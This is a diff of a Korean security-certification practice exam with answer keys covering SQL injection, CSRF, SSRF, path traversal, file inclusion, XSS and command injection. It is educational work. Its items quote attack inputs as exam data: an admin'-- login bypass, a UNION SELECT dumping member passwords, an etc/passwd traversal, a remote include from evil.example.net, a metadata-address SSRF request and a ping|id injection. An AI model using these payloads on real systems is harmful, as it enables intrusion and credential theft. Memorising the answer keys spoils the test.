@@ -80,19 +80,25 @@ ResultSet rs = ps.executeQuery();</code></pre>
 </section>
 
 <section class="q" id="q04">
-  <div class="q-head"><span class="q-no">04</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">SQL 인젝션</span><span class="tag">난이도 중</span></div>
-  <p class="q-body">화면 내용은 세 요청 모두 같았으나 응답 시간이 아래와 같았다. 진단자가 사용한 기법의 이름을 쓰시오(DBMS는 MySQL).</p>
+  <div class="q-head"><span class="q-no">04</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">SQL 인젝션</span><span class="tag">난이도 중</span><span class="tag hot">빈출</span></div>
+  <p class="q-body">(가)는 로그인 처리에 쓰인 질의 템플릿이고, (나)는 같은 서비스의 게시판 조회 페이지에 남은 접근 로그다(DBMS는 MySQL). 물음에 답하시오.</p>
+  <pre><code>(가) SELECT * FROM member WHERE user_id = '[아이디]' AND user_pw = '[비밀번호]'
+     아이디 칸에 admin'--␣(하이픈 둘 뒤에 공백 한 칸), 비밀번호 칸에 1234를 넣자 admin 계정으로 로그인되었다.
+
+(나) 1 "GET /board/view?no=7%20ORDER%20BY%204 HTTP/1.1" 500 1391
+     2 "GET /board/view?no=7%20ORDER%20BY%203 HTTP/1.1" 200 6204
+     3 "GET /board/view?no=-1%20UNION%20SELECT%201,user_id,user_pw%20FROM%20member HTTP/1.1" 200 9877</code></pre>
   <div class="q-box">
-  <p><code>id=10</code> → 0.12초</p>
-  <p><code>id=10 AND IF(1=1,SLEEP(5),0)</code> → 5.13초</p>
-  <p><code>id=10 AND IF(1=2,SLEEP(5),0)</code> → 0.11초</p>
+  <p>㉠ (가)에서 입력이 들어간 뒤 주석이 되어 효력을 잃은 조건을 완성된 질의의 글자 그대로 쓰시오.</p>
+  <p>㉡ (나)의 1·2행으로 알아낸 원래 질의의 결과 컬럼 수를 쓰시오.</p>
+  <p>㉢ (나)의 3행에 쓰인 SQL 인젝션 기법의 이름을 쓰시오.</p>
   </div>
-  <div class="write-lines"></div>
+  <div class="write-lines"></div><div class="write-lines"></div>
   <details class="ans"><summary>정답과 해설</summary>
-    <p><span class="ans-key">정답</span> 시간 기반 블라인드 SQL 인젝션</p>
-    <p>인정 답안: Time-based Blind SQL Injection, 시간 지연 기반 SQL 인젝션. "블라인드 SQL 인젝션"만 쓰면 부분 점수(50%).</p>
-    <p>채점 기준: "시간"과 "블라인드(또는 SQL 인젝션)"가 모두 있으면 만점.</p>
-    <p>해설: 조건이 참일 때만 지연 함수가 실행되어 응답이 5초 늦다. 화면 변화 없이 응답 시간만으로 참·거짓을 판정한다. 지연 함수는 DBMS마다 다르다(MSSQL <code>WAITFOR DELAY</code>, PostgreSQL <code>pg_sleep</code>). 개념편 그림 K11-4.</p>
+    <p><span class="ans-key">정답</span> ㉠ <code>AND user_pw = '1234'</code> ㉡ 3 ㉢ UNION 기반 SQL 인젝션</p>
+    <p>인정 답안: ㉠ "비밀번호 조건(<code>AND user_pw = '1234'</code>)", 끝의 작은따옴표까지 포함한 <code>' AND user_pw = '1234'</code> ㉢ UNION-based SQL Injection, UNION SELECT 공격, 인밴드(In-band) SQL 인젝션 중 UNION 기법.</p>
+    <p>채점 기준: 각 1/3. ㉠에 "비밀번호 조건"만 쓰고 질의 조각을 쓰지 않으면 절반. ㉢에 "SQL 인젝션"만 쓰면 0점(기법 이름을 물었다).</p>
+    <p>해설: (가)를 템플릿에 끼우면 <code>WHERE user_id = 'admin'-- ' AND user_pw = '1234'</code>가 된다. 입력의 작은따옴표가 개발자가 연 문자열을 닫고, MySQL에서 <code>--</code> 뒤에 공백이 오면 그 뒤 줄 끝까지가 주석이므로 비밀번호 조건이 사라져 아이디만 맞으면 로그인된다. 이것이 인증 우회(Authentication Bypass)다. (나)의 <code>%20</code>은 공백이다. 1행 <code>ORDER BY 4</code>가 500, 2행 <code>ORDER BY 3</code>이 200이므로 결과 컬럼은 3개다. UNION의 두 SELECT는 컬럼 수가 같아야 하므로 3행은 <code>1</code>을 채워 넣어 셋을 맞췄고, 원래 결과가 없도록 <code>no=-1</code>을 주어 회원 아이디·비밀번호가 게시글 화면 칸에 찍히게 했다. 응답 크기가 2행보다 크게 늘어 성공이 의심된다(개념편 2절 "판독: 입력을 끼워 완성된 질의로 읽는다"). 대책은 두 경우 모두 Prepared Statement다.</p>
   </details>
 </section>
 
@@ -169,7 +175,7 @@ Location: /member/changePw_ok.do</code></pre>
   <div class="write-lines"></div><div class="write-lines"></div>
   <details class="ans"><summary>정답과 해설</summary>
     <p><span class="ans-key">정답</span> ㉠ 사이트 간 요청 위조(CSRF, Cross-Site Request Forgery) ㉡ 예측 불가능한 CSRF 토큰 검증</p>
-    <p>인정 답안: ㉠ 크로스사이트 요청 위조, 크로스사이트 리퀘스트 변조, Cross-Site Request Forgery ㉡ "세션별 난수 토큰을 폼에 넣고 서버에서 비교", "동기화 토큰". 재인증(현재 비밀번호 확인)은 ㉡의 부분 점수(50%).</p>
+    <p>인정 답안: ㉠ 크로스사이트 요청 위조(2026판 기반시설 가이드와 KISA[Korea Internet &amp; Security Agency] 보안약점[Weakness]의 항목명), 크로스사이트 리퀘스트 변조(옛 판 기준 교재에서 쓰는 이름), Cross-Site Request Forgery ㉡ "세션별 난수 토큰을 폼에 넣고 서버에서 비교", "동기화 토큰". 재인증(현재 비밀번호 확인)은 ㉡의 부분 점수(50%).</p>
     <p>채점 기준: 각 50%. ㉡에 HttpOnly, HTTPS(HTTP over TLS), POST 사용을 쓰면 0점.</p>
     <p>해설: CSRF의 근거는 세 가지다. 다른 출처(<code>Origin</code>)에서 시작한 요청인데, 인증 수단은 쿠키뿐이고, 본문의 모든 값을 공격자가 미리 알 수 있는데도 처리되었다. CSRF 토큰은 동일 출처 정책(SOP, Same-Origin Policy) 때문에 공격자가 읽을 수 없는 값이므로 위조 요청을 가려낸다(개념편 4절, 그림 K11-9).</p>
   </details>
@@ -197,7 +203,7 @@ url=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F</code></pre>
   <div class="write-lines"></div>
   <details class="ans"><summary>정답과 해설</summary>
     <p><span class="ans-key">정답</span> 서버 측 요청 위조(SSRF, Server-Side Request Forgery)</p>
-    <p>인정 답안: Server-Side Request Forgery, 서버사이드 요청 위조, 서버사이드 리퀘스트 변조.</p>
+    <p>인정 답안: Server-Side Request Forgery, 서버사이드 요청 위조(2026판 기반시설 가이드·KISA 보안약점 항목명).</p>
     <p>채점 기준: 이름이 맞으면 만점. CSRF는 오답.</p>
     <p>해설: SSRF는 서버가 사용자가 준 URL로 직접 요청하는 기능을 이용한다. 169.254.169.254는 클라우드의 인스턴스 메타데이터 서비스(IMDS, Instance Metadata Service) 주소이며, 외부에서는 닿을 수 없지만 서버 자신은 접근할 수 있다. 응답 목록은 서버가 그 주소에 실제로 접속했다는 증거다(개념편 5절, 그림 K11-10).</p>
   </details>
@@ -240,7 +246,7 @@ url=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F</code></pre>
 
 <section class="q" id="q15">
   <div class="q-head"><span class="q-no">15</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">경로 조작</span><span class="tag">난이도 상</span></div>
-  <p class="q-body">다운로드 기능이 입력값에서 <code>../</code>를 찾아 한 번만 지우는(재검사하지 않는) 필터를 쓴다. 입력 <code>....//....//etc/passwd</code>가 필터를 거친 뒤의 문자열을 쓰시오.</p>
+  <p class="q-body">다운로드 기능이 입력값을 처음부터 끝까지 한 차례 훑어 <code>../</code>를 모두 지우되, 지운 결과를 다시 검사하지는 않는 필터를 쓴다. 입력 <code>....//....//etc/passwd</code>가 필터를 거친 뒤의 문자열을 쓰시오.</p>
   <div class="write-lines"></div>
   <details class="ans"><summary>정답과 해설</summary>
     <p><span class="ans-key">정답</span> ../../etc/passwd</p>
@@ -251,12 +257,12 @@ url=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F</code></pre>
 
 <section class="q" id="q16">
   <div class="q-head"><span class="q-no">16</span><span class="tag silgi">실기</span><span class="tag">단답형</span><span class="tag">파일 삽입</span><span class="tag">난이도 중</span></div>
-  <p class="q-body"><code>include($_GET['page'])</code>를 쓰는 PHP 페이지에서 <code>page=http://evil.example.net/t.txt</code> 요청으로 외부 파일 속 코드가 실행되었다. 이 공격이 성립하려면 php.ini에서 켜져(On) 있어야 하는 지시자의 이름을 쓰시오.</p>
+  <p class="q-body"><code>include($_GET['page'])</code>를 쓰는 PHP 페이지에서 <code>page=http://evil.example.net/t.txt</code> 요청으로 외부 파일 속 코드가 실행되었다. 이 공격이 성립했다면 기본값(Off)과 달리 php.ini에서 켜져(On) 있었다고 볼 수 있는 지시자의 이름을 쓰시오.</p>
   <div class="write-lines"></div>
   <details class="ans"><summary>정답과 해설</summary>
     <p><span class="ans-key">정답</span> allow_url_include</p>
-    <p>채점 기준: 정확한 이름이면 만점. <code>allow_url_fopen</code>만 쓰면 30%(원격 URL 열기 일반을 정하는 지시자로, include 계열의 원격 포함은 <code>allow_url_include</code>가 정한다).</p>
-    <p>해설: 외부 URL의 파일을 포함시키는 것은 RFI(Remote File Inclusion)다. <code>allow_url_include</code>의 기본값은 Off이므로, RFI가 되었다면 이 값이 켜져 있다는 뜻이다. 서버 안의 파일을 포함시키는 LFI(Local File Inclusion)는 이 설정과 무관하게 성립한다.</p>
+    <p>채점 기준: 정확한 이름이면 만점. <code>allow_url_include</code>와 <code>allow_url_fopen</code>을 함께 쓰면 만점. <code>allow_url_fopen</code>만 쓰면 30%(원격 URL 열기 일반을 정하는 지시자로 기본값이 On이며, include 계열의 원격 포함은 <code>allow_url_include</code>가 정한다).</p>
+    <p>해설: 외부 URL의 파일을 포함시키는 것은 RFI(Remote File Inclusion)다. <code>allow_url_include</code>의 기본값은 Off이므로, RFI가 되었다면 이 값이 켜져 있다는 뜻이다. 이 지시자는 <code>allow_url_fopen</code>도 켜져 있어야 동작하므로 RFI의 전제는 엄밀히 말해 두 지시자가 모두 On인 것이다. 서버 안의 파일을 포함시키는 LFI(Local File Inclusion)는 이 설정과 무관하게 성립한다.</p>
   </details>
 </section>
 
@@ -328,7 +334,7 @@ url=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F</code></pre>
     <li>조건 ② 업로드된 파일을 URL로 요청하면 서버가 실행한다. 대책: 웹 루트(Document Root) 밖에 저장, 저장 파일명을 서버가 난수로 생성(원래 이름은 DB에), 업로드 디렉터리의 스크립트 실행 권한 제거, 다운로드는 권한 확인 후 스크립트를 거쳐 <code>Content-Disposition: attachment</code>로 전송.</li>
     </ul>
     <p>채점 기준(10점): 조건 두 개 각 2점, 조건별 대책 각 3점(대책 하나당 1.5점, 최대 두 개). 확장자 "차단 목록"만 쓰면 해당 대책 0.5점.</p>
-    <p>해설: 웹셸(Web Shell)은 두 조건 중 하나만 끊어도 실행되지 않는다. 확장자 검증은 대체 확장자(<code>.phtml</code>, <code>.jspx</code>), 대소문자, 이중 확장자로 뚫리기 쉬우므로 조건 ②를 끊는 저장 방식이 더 확실한 방어다. 파일 업로드 취약점(File Upload Vulnerability)의 KISA(Korea Internet &amp; Security Agency) 소프트웨어 보안약점(Weakness) 항목명은 "위험한 형식 파일 업로드"다(개념편 7절, 그림 K11-12·K11-13).</p>
+    <p>해설: 웹셸(Web Shell)은 두 조건 중 하나만 끊어도 실행되지 않는다. 확장자 검증은 대체 확장자(<code>.phtml</code>, <code>.jspx</code>), 대소문자, 이중 확장자로 뚫리기 쉬우므로 조건 ②를 끊는 저장 방식이 더 확실한 방어다. 파일 업로드 취약점(File Upload Vulnerability)의 KISA 소프트웨어 보안약점(Weakness) 항목명은 "위험한 형식 파일 업로드"다(개념편 7절, 그림 K11-12·K11-13).</p>
   </details>
 </section>
 
@@ -350,9 +356,9 @@ url=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F</code></pre>
 if (!path.contains("../")) { send(new File(path)); }</code></pre>
   <div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
   <details class="ans"><summary>정답과 해설</summary>
-    <p><span class="ans-key">모범답안</span> 정규화 후 검증이란 입력을 실제로 사용할 마지막 형태, 곧 URL 디코딩을 마치고 <code>..</code>·심볼릭 링크(Symbolic Link)를 모두 풀어 얻은 실제 절대 경로로 바꾼 다음, 그 경로가 허용된 기준 디렉터리 안에 있는지를 검사하는 것이다. 제시된 코드는 정규화 전 문자열에서 <code>../</code>만 찾으므로 ① 윈도우 구분자 <code>..\</code> ② 검사 뒤에 다시 디코딩되는 인코딩 표기 ③ 기준 디렉터리 안에 심어 둔 심볼릭 링크 등을 막지 못하고, 기준 디렉터리 밖인지 여부를 전혀 확인하지 않는다. 바른 방식은 <code>Paths.get(base).resolve(file).toRealPath()</code>처럼 실제 경로를 구한 뒤 <code>startsWith(base)</code>로 경로 단위 비교를 하거나, 파일을 식별 번호로 지정해 경로를 서버가 정하는 것이다.</p>
+    <p><span class="ans-key">모범답안</span> 정규화 후 검증이란 입력을 실제로 사용할 마지막 형태, 곧 URL 디코딩을 마치고 <code>..</code>·심볼릭 링크(Symbolic Link)를 모두 풀어 얻은 실제 절대 경로로 바꾼 다음, 그 경로가 허용된 기준 디렉터리 안에 있는지를 검사하는 것이다. 제시된 코드는 정규화 전 문자열에서 <code>../</code>만 찾으므로 ① 윈도우 서버에서의 구분자 <code>..\</code> ② 기준 디렉터리 안에 심어 둔 심볼릭 링크 ③ (<code>send()</code>나 그 아래 계층이 값을 한 번 더 디코딩·변환한다면) 검사를 통과한 뒤에야 <code>../</code>가 되는 인코딩 표기 등을 막지 못하고, 기준 디렉터리 밖인지 여부를 전혀 확인하지 않는다. 바른 방식은 <code>Paths.get(base).resolve(file).toRealPath()</code>처럼 실제 경로를 구한 뒤 <code>startsWith(base)</code>로 경로 단위 비교를 하거나, 파일을 식별 번호로 지정해 경로를 서버가 정하는 것이다.</p>
     <p>채점 기준(10점): 정규화 후 검증의 의미 4점(마지막 형태로 변환 2, 기준 디렉터리 안인지 검사 2), 코드의 문제점 4점(우회 예 하나당 1점, 최대 2점 + 범위 검사 부재 2점), 바른 방식 2점.</p>
-    <p>해설: 문자열 접두어 비교를 쓸 때는 <code>/var/www/app/files2</code>도 통과하지 않도록 끝에 구분자를 붙인다. 자바의 <code>Path.startsWith</code>는 디렉터리 이름 단위로 비교하므로 이 함정이 없다(개념편 8절 심화).</p>
+    <p>해설: ③은 조건부다. <code>getParameter</code>는 이미 한 번 디코딩한 값을 돌려주고 <code>java.io.File</code>은 URL 인코딩(URL Encoding)을 풀지 않으므로, 제시된 두 줄만 보면 <code>%252e%252e%252f</code>는 <code>%2e%2e%2f</code>라는 글자 그대로의 파일 이름이 될 뿐이다. 검사 뒤에 디코딩하는 단계가 따로 있을 때만 우회가 된다. 그래서 이 코드에서 확실히 성립하는 문제점은 ①·② 같은 정규화 전 검사의 한계와 범위 검사 부재다. 문자열 접두어 비교를 쓸 때는 <code>/var/www/app/files2</code>도 통과하지 않도록 끝에 구분자를 붙인다. 자바의 <code>Path.startsWith</code>는 디렉터리 이름 단위로 비교하므로 이 함정이 없다(개념편 8절 심화).</p>
   </details>
 </section>
 
@@ -396,7 +402,7 @@ if (!path.contains("../")) { send(new File(path)); }</code></pre>
 4 203.0.113.7 - - [08/Dec/2026:10:16:02 +0900] "GET /download.jsp?file=..%2F..%2F..%2F..%2Fetc%2Fpasswd HTTP/1.1" 200 2381 "-" "Mozilla/5.0"
 5 203.0.113.7 - - [08/Dec/2026:10:16:40 +0900] "GET /search?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E HTTP/1.1" 200 4410 "-" "Mozilla/5.0"
 6 203.0.113.7 - - [08/Dec/2026:10:17:02 +0900] "GET /tools/ping.php?ip=127.0.0.1 HTTP/1.1" 200 540 "-" "Mozilla/5.0"
-7 203.0.113.7 - - [08/Dec/2026:10:17:15 +0900] "GET /tools/ping.php?ip=127.0.0.1%7Cid HTTP/1.1" 200 612 "-" "Mozilla/5.0"</code></pre>
+7 203.0.113.7 - - [08/Dec/2026:10:17:15 +0900] "GET /tools/ping.php?ip=127.0.0.1%7Cid HTTP/1.1" 200 338 "-" "Mozilla/5.0"</code></pre>
   <div class="q-box">
   <p>(1) 2·3·4·5·7행의 요청 값을 URL 디코딩하고, 각각 어떤 공격 시도인지 쓰시오.</p>
   <p>(2) 1~3행의 상태 코드와 응답 크기로 판단할 수 있는 것을 쓰시오.</p>
@@ -413,12 +419,12 @@ if (!path.contains("../")) { send(new File(path)); }</code></pre>
     <rect x="10" y="82" width="700" height="30" rx="4" class="bx-cipher"/><text x="24" y="102">3</text><text x="70" y="102" class="t-m">id=10 AND 1=2</text><text x="420" y="102">SQL 인젝션</text><text x="590" y="102" class="t-s">크기 차이: 조건 평가</text>
     <rect x="10" y="118" width="700" height="30" rx="4" class="bx-cipher"/><text x="24" y="138">4</text><text x="70" y="138" class="t-m">file=../../../../etc/passwd</text><text x="420" y="138">경로 조작</text><text x="590" y="138" class="t-s">200: 성공 의심</text>
     <rect x="10" y="154" width="700" height="30" rx="4" class="bx-cipher"/><text x="24" y="174">5</text><text x="70" y="174" class="t-m">q=&lt;script&gt;alert(1)&lt;/script&gt;</text><text x="420" y="174">반사형 XSS</text><text x="590" y="174" class="t-s">응답 본문 확인 필요</text>
-    <rect x="10" y="190" width="700" height="30" rx="4" class="bx-cipher"/><text x="24" y="210">7</text><text x="70" y="210" class="t-m">ip=127.0.0.1|id</text><text x="420" y="210">OS 명령 실행</text><text x="590" y="210" class="t-s">6행보다 72바이트 큼</text>
+    <rect x="10" y="190" width="700" height="30" rx="4" class="bx-cipher"/><text x="24" y="210">7</text><text x="70" y="210" class="t-m">ip=127.0.0.1|id</text><text x="420" y="210">OS 명령 실행</text><text x="590" y="210" class="t-s">6행보다 작음</text>
     </svg>
     <figcaption><b>그림 K11-P1</b> 26번의 줄별 판정. <code>%27</code>=작은따옴표, <code>%20</code>=공백, <code>%3D</code>=등호, <code>%2F</code>=슬래시, <code>%3C</code>·<code>%3E</code>=꺾쇠, <code>%7C</code>=파이프.</figcaption>
     </figure>
     <ul>
-    <li>(1) 그림 K11-P1과 같다. 7행의 <code>|</code>는 앞 명령의 출력을 뒤 명령으로 넘기는 파이프로, 결과적으로 <code>id</code>가 실행되어 그 출력이 응답에 나온다.</li>
+    <li>(1) 그림 K11-P1과 같다. 7행의 <code>|</code>는 앞 명령의 출력을 뒤 명령의 입력으로 넘기는 파이프다. <code>id</code>는 입력을 읽지 않으므로 ping의 출력은 화면에 나오지 않고 <code>id</code>의 출력 한 줄만 응답에 나온다. 그래서 7행 응답(338바이트)이 정상 ping 결과를 담은 6행(540바이트)보다 작다. <code>;</code>를 썼다면 ping 결과 뒤에 <code>id</code> 결과가 덧붙어 6행보다 커졌을 것이다.</li>
     <li>(2) 1행(정상) 5,120바이트, 3행(<code>AND 1=2</code>) 1,830바이트로 크기가 달라졌다. 입력한 조건이 SQL 질의에서 평가되었다는 뜻이므로 SQL 인젝션 취약 가능성이 높다. 2행의 500은 따옴표가 SQL 문법을 깨뜨렸다는 보조 근거다.</li>
     <li>(3) 접근 로그에는 요청과 상태 코드·크기만 남고 응답 본문은 남지 않는다. XSS 성공은 응답 본문에 <code>&lt;script&gt;</code>가 인코딩 없이 나왔는지로 판단하므로, 같은 요청을 재현해 응답 본문을 보거나(또는 WAF·애플리케이션 로그) 출력 코드를 확인해야 한다. 200은 페이지가 정상 응답했다는 뜻일 뿐이다.</li>
     </ul>
@@ -526,6 +532,7 @@ Content-Type: image/png
     </table>
     </div>
     <p>채점 기준(12점): 취약점 하나당 근거 2점 + 조치 2점, 최대 세 개(네 개를 모두 맞게 써도 12점).</p>
+    <p>참고: 표의 이름은 일반 용어다. 2026판 기반시설 가이드의 항목명으로는 넷 모두 "불충분한 세션 관리"(세션 ID가 평문 HTTP로 오가는 문제까지 보면 "데이터 평문 전송"도 함께)에 해당한다.</p>
     <p>해설: 세 가지 문제가 겹치면 공격자는 자기가 받은 세션 ID를 URL에 넣어 피해자에게 보내고(세션 고정), 피해자가 로그인한 뒤 그 ID로 접속하며, 피해자가 로그아웃해도 계속 쓸 수 있다. 세션 하이재킹(Session Hijacking)과 달리 ID를 훔칠 필요가 없다는 점이 세션 고정의 특징이다(개념편 11절).</p>
   </details>
 </section>
@@ -551,7 +558,7 @@ allow_url_include = Off
     <p><span class="ans-key">모범답안</span></p>
     <ul>
     <li>(가) 성공. 서버 안의 파일을 포함하는 LFI이며, <code>open_basedir</code>가 없어 디렉터리 밖 파일도 열린다. PHP 코드가 아닌 파일은 내용이 그대로 출력된다.</li>
-    <li>(나) 성공. <code>php://filter</code>는 원격 URL이 아니라 PHP 내부 스트림이므로 <code>allow_url_include</code>가 Off여도 쓸 수 있다. <code>config.php</code>를 실행하지 않고 소스를 Base64로 출력하므로 DB 계정 등이 노출된다.</li>
+    <li>(나) 성공. <code>php://filter</code>에 대한 <code>allow_url_include</code> 제한은 감싼 대상을 따르는데, 여기서 감싼 대상(<code>resource=config.php</code>)은 서버 안의 로컬 파일이므로 <code>allow_url_include</code>가 Off여도 쓸 수 있다. <code>config.php</code>를 실행하지 않고 소스를 Base64로 출력하므로 DB 계정 등이 노출된다.</li>
     <li>(다) 실패. 외부 URL을 include하는 RFI는 <code>allow_url_include = On</code>일 때만 성립한다. <code>allow_url_fopen = On</code>만으로는 include 계열의 원격 포함이 허용되지 않는다.</li>
     <li>조치(코드): 입력을 파일 이름으로 쓰지 않고 키로만 쓴다. 예) <code>$pages = ['home'=&gt;'home.php','notice'=&gt;'notice.php']; include __DIR__.'/pages/'.($pages[$_GET['page'] ?? 'home'] ?? 'home.php');</code></li>
     <li>조치(설정): <code>allow_url_include = Off</code> 유지, 원격 열기가 필요 없으면 <code>allow_url_fopen = Off</code>, <code>open_basedir</code>로 열 수 있는 디렉터리를 애플리케이션 경로로 제한.</li>
@@ -571,7 +578,7 @@ allow_url_include = Off
 <tr><td class="c"><a href="#q01">01</a></td><td>단답</td><td>㉠ SQL 인젝션 ㉡ 블라인드(불리언 기반) SQL 인젝션</td></tr>
 <tr><td class="c"><a href="#q02">02</a></td><td>단답</td><td><code>${userId}</code> → <code>#{userId}</code></td></tr>
 <tr><td class="c"><a href="#q03">03</a></td><td>단답</td><td>㉠ prepareStatement ㉡ ?</td></tr>
-<tr><td class="c"><a href="#q04">04</a></td><td>단답</td><td>시간 기반 블라인드 SQL 인젝션</td></tr>
+<tr><td class="c"><a href="#q04">04</a></td><td>단답</td><td>㉠ <code>AND user_pw = '1234'</code> ㉡ 3 ㉢ UNION 기반 SQL 인젝션</td></tr>
 <tr><td class="c"><a href="#q05">05</a></td><td>단답</td><td>㉠ 2 ㉡ 반사형 XSS</td></tr>
 <tr><td class="c"><a href="#q06">06</a></td><td>단답</td><td>㉠ DOM 기반 XSS ㉡ textContent</td></tr>
 <tr><td class="c"><a href="#q07">07</a></td><td>단답</td><td>ENT_QUOTES</td></tr>
